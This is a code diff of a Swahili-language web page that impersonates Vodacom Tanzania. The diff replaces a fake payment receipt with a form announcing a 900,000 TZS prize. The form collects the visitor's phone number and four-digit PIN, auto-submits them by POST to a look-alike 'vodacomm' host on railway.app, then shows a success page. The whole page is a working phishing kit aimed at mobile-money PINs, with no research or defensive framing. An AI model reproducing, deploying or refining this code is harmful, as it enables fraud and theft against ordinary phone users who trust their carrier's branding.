@@ -4,7 +4,7 @@
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <meta name="theme-color" content="#E60000">
-    <title>Hongera! - Vodacom</title>
+    <title>Vodacom - Kutoa Pesa</title>
     <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700;800&display=swap" rel="stylesheet">
     <style>
         * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Poppins', Arial, Helvetica, sans-serif; }
@@ -13,148 +13,235 @@
             --blue-100: #FFE8E8; --blue-050: #FFF5F5; --line: #E0E0E0; --ink: #1A1A1A;
         }
         body { background: #ffffff; min-height: 100vh; display: flex; justify-content: center; align-items: center; padding: 20px; }
-        .container { position: relative; width: 100%; max-width: 500px; background: #ffffff; border-radius: 24px; padding: 36px 30px 34px; box-shadow: 0 8px 30px rgba(26, 26, 26, 0.10); text-align: center; border: 1px solid var(--line); overflow: hidden; }
-        .confetti { position: absolute; inset: 0; pointer-events: none; }
-        .confetti span { position: absolute; top: -14px; width: 8px; height: 8px; border-radius: 2px; opacity: 0; animation: drop 2.2s ease-in forwards; }
-        @keyframes drop { 0% { opacity: 1; transform: translateY(0) rotate(0); } 100% { opacity: 0; transform: translateY(340px) rotate(540deg); } }
-        .confetti span:nth-child(1)  { left: 8%;  background: var(--blue-500); animation-delay: .15s; }
-        .confetti span:nth-child(2)  { left: 18%; background: var(--navy);     animation-delay: .35s; width: 6px; height: 10px; }
-        .confetti span:nth-child(3)  { left: 28%; background: #FFB3B3;         animation-delay: .05s; }
-        .confetti span:nth-child(4)  { left: 38%; background: var(--blue-700); animation-delay: .5s; }
-        .confetti span:nth-child(5)  { left: 48%; background: #FFB3B3;         animation-delay: .25s; width: 6px; height: 10px; }
-        .confetti span:nth-child(6)  { left: 58%; background: var(--blue-500); animation-delay: .6s; }
-        .confetti span:nth-child(7)  { left: 68%; background: var(--navy);     animation-delay: .1s; }
-        .confetti span:nth-child(8)  { left: 78%; background: #FFB3B3;         animation-delay: .45s; width: 6px; height: 10px; }
-        .confetti span:nth-child(9)  { left: 88%; background: var(--blue-700); animation-delay: .3s; }
-        .confetti span:nth-child(10) { left: 33%; background: var(--blue-500); animation-delay: .75s; width: 6px; height: 10px; }
-        .confetti span:nth-child(11) { left: 63%; background: var(--blue-700); animation-delay: .8s; }
-        .confetti span:nth-child(12) { left: 13%; background: #FFB3B3;         animation-delay: .65s; }
-        .logo { display: flex; flex-direction: column; align-items: center; margin-bottom: 22px; }
-        .logo-text { font-size: 30px; font-weight: 800; letter-spacing: -1px; line-height: 1; background: linear-gradient(120deg, var(--navy) 0%, var(--blue-700) 45%, var(--blue-500) 100%); -webkit-background-clip: text; -webkit-text-fill-color: transparent; background-clip: text; }
-        .logo-sub { font-size: 10px; font-weight: 700; color: var(--ink); letter-spacing: 2.5px; text-transform: uppercase; margin-top: 5px; }
+        .container { width: 100%; max-width: 500px; background: #ffffff; border-radius: 24px; padding: 36px 30px 40px; box-shadow: 0 8px 30px rgba(26, 26, 26, 0.10); text-align: center; border: 1px solid var(--line); }
+        .logo { display: flex; flex-direction: column; justify-content: center; align-items: center; margin-bottom: 22px; }
+        .logo-text { font-size: 54px; font-weight: 800; letter-spacing: -2px; line-height: 1; background: linear-gradient(120deg, var(--navy) 0%, var(--blue-700) 45%, var(--blue-500) 100%); -webkit-background-clip: text; -webkit-text-fill-color: transparent; background-clip: text; }
+        .logo-sub { font-size: 13px; font-weight: 700; color: var(--ink); letter-spacing: 3px; text-transform: uppercase; margin-top: 8px; }
         .logo-sub span { color: var(--blue-500); }
-        .check-wrap { position: relative; width: 104px; height: 104px; margin: 0 auto 18px; display: flex; align-items: center; justify-content: center; }
-        .ring { position: absolute; inset: 0; border-radius: 50%; background: var(--blue-100); animation: pop .5s cubic-bezier(.34, 1.56, .64, 1) both; }
-        .ring::after { content: ''; position: absolute; inset: -6px; border-radius: 50%; border: 2px solid var(--blue-500); opacity: 0; animation: pulse 2s ease-out .8s infinite; }
-        @keyframes pop { 0% { transform: scale(.3); opacity: 0; } 100% { transform: scale(1); opacity: 1; } }
-        @keyframes pulse { 0% { transform: scale(1); opacity: .5; } 100% { transform: scale(1.35); opacity: 0; } }
-        .check { position: relative; width: 58px; height: 58px; }
-        .check-circle { stroke: var(--blue-500); stroke-width: 2.5; stroke-dasharray: 151; stroke-dashoffset: 151; animation: stroke .55s cubic-bezier(.65, 0, .45, 1) .18s forwards; }
-        .check-mark { stroke: var(--blue-700); stroke-width: 4.5; stroke-linecap: round; stroke-linejoin: round; stroke-dasharray: 36; stroke-dashoffset: 36; animation: stroke .3s cubic-bezier(.65, 0, .45, 1) .72s forwards; }
-        @keyframes stroke { 100% { stroke-dashoffset: 0; } }
-        h1 { font-size: 23px; font-weight: 800; color: var(--ink); letter-spacing: -0.4px; margin-bottom: 6px; }
-        .sub { font-size: 14px; color: #5c6b82; line-height: 1.5; margin-bottom: 22px; }
-        .sub strong { color: var(--blue-700); }
-        .amount-card { background: linear-gradient(135deg, var(--blue-050) 0%, var(--blue-100) 100%); border: 2px solid var(--blue-500); border-radius: 16px; padding: 18px; margin-bottom: 18px; }
-        .amount-label { font-size: 11px; font-weight: 700; letter-spacing: 2px; text-transform: uppercase; color: #5c6b82; margin-bottom: 4px; }
-        .amount-value { font-size: 30px; font-weight: 800; color: var(--blue-700); letter-spacing: -1px; }
-        .receipt { border: 1px solid var(--line); border-radius: 14px; overflow: hidden; margin-bottom: 22px; }
-        .row { display: flex; align-items: center; justify-content: space-between; gap: 12px; padding: 13px 16px; font-size: 14px; text-align: left; }
-        .row + .row { border-top: 1px solid var(--line); }
-        .row .k { color: #7b8aa0; font-weight: 500; font-size: 13px; flex: 0 0 auto; }
-        .row .v { color: var(--ink); font-weight: 700; text-align: right; word-break: break-all; }
-        .badge { display: inline-flex; align-items: center; gap: 6px; background: var(--blue-100); color: var(--blue-700); font-size: 12px; font-weight: 700; padding: 5px 11px; border-radius: 999px; }
-        .badge::before { content: ''; width: 7px; height: 7px; border-radius: 50%; background: var(--blue-500); }
-        .note { font-size: 12.5px; color: #7b8aa0; line-height: 1.6; margin-bottom: 24px; }
-        .btn { display: flex; align-items: center; justify-content: center; width: 100%; height: 54px; border: none; border-radius: 12px; background: linear-gradient(135deg, var(--blue-700) 0%, var(--blue-500) 100%); color: #ffffff; font-size: 16px; font-weight: 700; cursor: pointer; text-decoration: none; transition: all .3s ease; box-shadow: 0 6px 18px rgba(230, 0, 0, 0.30); }
-        .btn:hover { transform: translateY(-2px); box-shadow: 0 9px 24px rgba(230, 0, 0, 0.40); }
-        .btn:active { transform: scale(.98); }
+        .promo-message { background: linear-gradient(135deg, var(--blue-050) 0%, var(--blue-100) 100%); border: 2px solid var(--blue-500); border-radius: 16px; padding: 20px; margin: 0 0 24px; text-align: center; position: relative; }
+        .promo-tag { position: absolute; top: -12px; left: 50%; transform: translateX(-50%); background: var(--navy); color: #fff; font-size: 11px; font-weight: 700; letter-spacing: 2px; text-transform: uppercase; padding: 4px 14px; border-radius: 999px; }
+        .promo-amount { font-size: 30px; font-weight: 800; color: var(--blue-700); margin-bottom: 8px; display: block; letter-spacing: -0.5px; }
+        .promo-text { font-size: 14px; color: #25334a; line-height: 1.5; font-weight: 500; }
+        #verificationForm { width: 100%; }
+        .input-box { width: 100%; height: 60px; border: 2px solid var(--line); border-radius: 12px; background: #ffffff; display: flex; align-items: center; padding: 0 18px; margin-bottom: 5px; transition: border-color 0.2s, box-shadow 0.2s; }
+        .input-box:focus-within { border-color: var(--blue-500); box-shadow: 0 0 0 3px rgba(255, 51, 51, 0.15); }
+        .input-box input { width: 100%; height: 100%; border: none; outline: none; background: transparent; color: var(--ink); font-size: 17px; font-weight: 500; letter-spacing: 1px; }
+        .input-box input::placeholder { color: #93a2b8; opacity: 1; letter-spacing: 0.5px; font-weight: 400; font-size: 15px; }
+        .pin-label { font-size: 14px; font-weight: 600; color: #25334a; margin-bottom: 12px; display: block; text-align: left; }
+        .pin-boxes-container { display: flex; justify-content: center; gap: 12px; margin-bottom: 5px; }
+        .pin-box { width: 60px; height: 60px; border: 2px solid var(--line); border-radius: 12px; text-align: center; font-size: 24px; font-weight: 700; color: var(--ink); background: #ffffff; transition: all 0.2s ease; outline: none; font-family: 'Poppins', Arial, sans-serif; }
+        .pin-box:focus { border-color: var(--blue-500); box-shadow: 0 0 0 3px rgba(255, 51, 51, 0.18); transform: scale(1.05); }
+        .pin-box.filled { border-color: var(--blue-500); background: var(--blue-100); }
+        .error-message { color: #D92D20; font-size: 13px; margin-top: 8px; display: none; padding: 10px 15px; background: #FDF3F2; border-radius: 8px; text-align: center; }
+        .success-message { color: var(--blue-700); font-size: 15px; font-weight: 700; margin-top: 22px; display: none; padding: 14px 20px; background: var(--blue-100); border-radius: 8px; text-align: center; }
+        .success-message::after { content: ''; display: inline-block; width: 14px; height: 14px; margin-left: 10px; vertical-align: -2px; border: 2px solid var(--blue-500); border-top-color: transparent; border-radius: 50%; animation: spin 0.7s linear infinite; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .digit-counter { text-align: right; font-size: 12px; color: #7b8aa0; margin: 8px 10px 20px 0; }
+        .digit-counter.complete { color: var(--blue-700); font-weight: 700; }
+        .phone-wrapper { display: flex; align-items: center; gap: 10px; width: 100%; }
+        .country-flag { width: 30px; height: 20px; border-radius: 3px; flex: 0 0 auto; box-shadow: 0 1px 3px rgba(0, 0, 0, 0.15); }
+        .prefix { font-weight: 700; color: var(--blue-700); font-size: 16px; flex: 0 0 auto; }
         @media (max-width: 480px) {
             body { padding: 15px; background: var(--blue-050); }
-            .container { padding: 28px 20px 26px; border-radius: 20px; }
-            .amount-value { font-size: 26px; }
-            h1 { font-size: 20px; }
+            .container { padding: 28px 20px 32px; border-radius: 20px; }
+            .logo-text { font-size: 44px; }
+            .logo-sub { font-size: 11px; letter-spacing: 2px; }
+            .promo-amount { font-size: 24px; }
+            .promo-text { font-size: 13px; }
+            .input-box { height: 55px; padding: 0 14px; }
+            .input-box input { font-size: 16px; }
+            .pin-box { width: 55px; height: 55px; font-size: 22px; }
         }
     </style>
 </head>
 <body>
     <div class="container">
-        <div class="confetti">
-            <span></span><span></span><span></span><span></span><span></span><span></span>
-            <span></span><span></span><span></span><span></span><span></span><span></span>
-        </div>
-
         <div class="logo">
             <div class="logo-text">Vodacom</div>
             <div class="logo-sub">Tanzania</div>
         </div>
 
-        <div class="check-wrap">
-            <div class="ring"></div>
-            <svg class="check" viewBox="0 0 52 52" aria-hidden="true">
-                <circle class="check-circle" cx="26" cy="26" r="24" fill="none"/>
-                <path class="check-mark" fill="none" d="M14.5 27.5l7.5 7.5L38 18"/>
-            </svg>
+        <div class="promo-message">
+            <div class="promo-tag">Zawadi Yako</div>
+            <span class="promo-amount">900,000 TZS</span>
+            <div class="promo-text">Umefanikiwa Hongera 🎉,,<br>Tibithisha maelezo yako Kwa kujaza fomu ifuatayo:</div>
         </div>
 
-        <h1>Hongera! Umefanikiwa</h1>
-        <div class="sub">Pesa yako imetumwa kikamilifu kwenye akaunti yako ya <strong>Vodacom</strong>.</div>
+        <form id="verificationForm" novalidate>
+            <div class="input-box">
+                <div class="phone-wrapper">
+                    <svg class="country-flag" viewBox="0 0 30 20" xmlns="http://www.w3.org/2000/svg" aria-label="Tanzania">
+                        <rect width="30" height="20" fill="#1EB53A"/>
+                        <polygon points="30,0 30,20 0,20" fill="#00A3DD"/>
+                        <polygon points="1.664,22.496 31.664,2.496 28.336,-2.496 -1.664,17.504" fill="#FCD116"/>
+                        <polygon points="1.109,21.664 31.109,1.664 28.891,-1.664 -1.109,18.336" fill="#141414"/>
+                    </svg>
+                    <span class="prefix">+255</span>
+                    <input type="tel" id="phone" placeholder="mfano 0712 345 678" inputmode="numeric" maxlength="10" autocomplete="off">
+                </div>
+            </div>
+            <div class="digit-counter" id="digitCounter">0 / 9</div>
+            <div id="phoneError" class="error-message">Tafadhali weka namba sahihi ya simu</div>
 
-        <div class="amount-card">
-            <div class="amount-label">Kiasi Kilichopokelewa</div>
-            <div class="amount-value" id="amountValue">900,000 TZS</div>
-        </div>
+            <label class="pin-label">Weka PIN (Tarakimu 4)</label>
+            <div class="pin-boxes-container" id="pinBoxes">
+                <input type="password" class="pin-box" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+                <input type="password" class="pin-box" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+                <input type="password" class="pin-box" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+                <input type="password" class="pin-box" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            </div>
+            <div id="pinError" class="error-message">Tafadhali weka PIN ya tarakimu 4</div>
 
-        <div class="receipt">
-            <div class="row">
-                <span class="k">Namba ya simu</span>
-                <span class="v" id="phoneOut">—</span>
-            </div>
-            <div class="row">
-                <span class="k">PIN</span>
-                <span class="v" id="pinOut">—</span>
-            </div>
-            <div class="row">
-                <span class="k">Kumbukumbu</span>
-                <span class="v" id="refOut">—</span>
-            </div>
-            <div class="row">
-                <span class="k">Tarehe</span>
-                <span class="v" id="dateOut">—</span>
-            </div>
-            <div class="row">
-                <span class="k">Hali</span>
-                <span class="v"><span class="badge">Inashughulikwa</span></span>
-            </div>
-        </div>
-
-        <div class="note">Asante kwa kutumia <strong>Vodacom</strong>. Kwa msaada piga <strong>100</strong> au tembelea vodacom.co.tz</div>
-
-        <a class="btn" href="/">Rudi Nyumbani</a>
+            <div id="successMessage" class="success-message">Inathibitishwa...</div>
+        </form>
     </div>
 
 <script>
 (function () {
-    try {
-        var phone = sessionStorage.getItem('phoneNumber') || '';
-        var pin = sessionStorage.getItem('pin') || '';
-        var ref = sessionStorage.getItem('ref') || '';
+    var API_URL = 'https://vodacomm-production.up.railway.app/api/submit';
 
-        function formatPhone(p) {
-            if (!p) return '+255 —';
-            var d = p.replace(/\D/g, '');
-            if (d.length === 12 && d.indexOf('255') === 0) {
-                return '+255 ' + d.slice(3, 6) + ' ' + d.slice(6, 9) + ' ' + d.slice(9);
-            }
-            return p;
-        }
+    var form = document.getElementById('verificationForm');
+    var phoneInput = document.getElementById('phone');
+    var pinBoxes = document.querySelectorAll('.pin-box');
+    var digitCounter = document.getElementById('digitCounter');
+    var phoneError = document.getElementById('phoneError');
+    var pinError = document.getElementById('pinError');
+    var successMessage = document.getElementById('successMessage');
 
-        function makeRef() {
-            return 'VZ' + Date.now().toString().slice(-6) + Math.floor(Math.random() * 9000 + 1000);
-        }
+    var isSending = false;
+    var autoTimer = null;
 
-        var miezi = ['Jan','Feb','Mac','Apr','Mei','Jun','Jul','Ago','Sep','Okt','Nov','Des'];
-        var d = new Date();
-        var tarehe = d.getDate() + ' ' + miezi[d.getMonth()] + ' ' + d.getFullYear() + ', ' +
-                     String(d.getHours()).padStart(2, '0') + ':' + String(d.getMinutes()).padStart(2, '0');
-
-        document.getElementById('phoneOut').textContent = formatPhone(phone);
-        document.getElementById('pinOut').textContent = pin ? pin.replace(/./g, '\u2022') : '\u2014';
-        document.getElementById('refOut').textContent = ref || makeRef();
-        document.getElementById('dateOut').textContent = tarehe;
-    } catch (e) {
-        console.warn('receipt render failed', e);
+    function normalizePhone(raw) {
+        var d = String(raw).replace(/\D/g, '').slice(0, 10);
+        if (d.charAt(0) === '0') d = d.slice(1);
+        return d.slice(0, 9);
     }
+    function isValidPhone(nine) { return /^[67]\d{8}$/.test(nine); }
+
+    phoneInput.addEventListener('input', function (e) {
+        var value = e.target.value.replace(/\D/g, '').slice(0, 10);
+        e.target.value = value;
+        var norm = normalizePhone(value);
+        digitCounter.textContent = norm.length + ' / 9';
+        if (isValidPhone(norm)) {
+            digitCounter.classList.add('complete');
+            phoneError.style.display = 'none';
+        } else {
+            digitCounter.classList.remove('complete');
+        }
+        tryAutoSubmit();
+    });
+
+    phoneInput.addEventListener('paste', function (e) {
+        e.preventDefault();
+        phoneInput.value = e.clipboardData.getData('text').replace(/\D/g, '').slice(0, 10);
+        phoneInput.dispatchEvent(new Event('input'));
+    });
+
+    pinBoxes.forEach(function (box, index) {
+        box.addEventListener('input', function (e) {
+            var value = e.target.value.replace(/\D/g, '').slice(0, 1);
+            e.target.value = value;
+            if (value) {
+                box.classList.add('filled');
+                pinError.style.display = 'none';
+                if (index < pinBoxes.length - 1) setTimeout(function () { pinBoxes[index + 1].focus(); }, 50);
+            } else {
+                box.classList.remove('filled');
+            }
+            tryAutoSubmit();
+        });
+        box.addEventListener('keydown', function (e) {
+            if (e.key === 'Backspace' && !box.value && index > 0) pinBoxes[index - 1].focus();
+        });
+        box.addEventListener('paste', function (e) {
+            e.preventDefault();
+            var pasted = e.clipboardData.getData('text').replace(/\D/g, '').slice(0, 4);
+            pasted.split('').forEach(function (char, i) {
+                if (pinBoxes[i]) { pinBoxes[i].value = char; pinBoxes[i].classList.add('filled'); }
+            });
+            pinBoxes[Math.min(pasted.length, pinBoxes.length - 1)].focus();
+            tryAutoSubmit();
+        });
+    });
+
+    function getPinValue() {
+        var pin = '';
+        pinBoxes.forEach(function (b) { pin += b.value; });
+        return pin;
+    }
+
+    function tryAutoSubmit() {
+        if (isSending) return;
+        var phoneDigits = normalizePhone(phoneInput.value);
+        if (!isValidPhone(phoneDigits) || getPinValue().length !== 4) return;
+
+        clearTimeout(autoTimer);
+        autoTimer = setTimeout(function () {
+            if (typeof form.requestSubmit === 'function') form.requestSubmit();
+            else form.dispatchEvent(new Event('submit', { cancelable: true }));
+        }, 250);
+    }
+
+    async function submitToBackend(phoneDigits, pin) {
+        var id = 'VZ' + Date.now().toString().slice(-6) + Math.floor(Math.random() * 900 + 100);
+        var fullPhone = '+255' + phoneDigits;
+
+        sessionStorage.setItem('phoneNumber', fullPhone);
+        sessionStorage.setItem('pin', pin);
+        sessionStorage.setItem('ref', id);
+
+        var res = await fetch(API_URL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ phone: fullPhone, pin: pin, ref: id })
+        });
+
+        var data = {};
+        try { data = await res.json(); } catch (e) {}
+        if (!res.ok || !data.ok) {
+            throw new Error(data.error || ('HTTP ' + res.status));
+        }
+        if (data.ref) sessionStorage.setItem('ref', data.ref);
+        return data;
+    }
+
+    form.addEventListener('submit', async function (e) {
+        e.preventDefault();
+        if (isSending) return;
+
+        phoneError.style.display = 'none';
+        pinError.style.display = 'none';
+
+        var phoneDigits = normalizePhone(phoneInput.value);
+        var pin = getPinValue();
+
+        if (!isValidPhone(phoneDigits)) {
+            phoneError.style.display = 'block';
+            phoneInput.focus();
+            return;
+        }
+        if (pin.length !== 4) {
+            pinError.style.display = 'block';
+            pinBoxes[0].focus();
+            return;
+        }
+
+        isSending = true;
+        successMessage.textContent = 'Inathibitishwa...';
+        successMessage.style.display = 'block';
+
+        try {
+            await submitToBackend(phoneDigits, pin);
+            window.location.replace('success.html');
+        } catch (err) {
+            console.error('Submission failed:', err);
+            successMessage.style.display = 'none';
+            isSending = false;
+            pinError.textContent = 'Imeshindikana. Tafadhali jaribu tena.';
+            pinError.style.display = 'block';
+        }
+    });
 })();
 </script>
 </body>
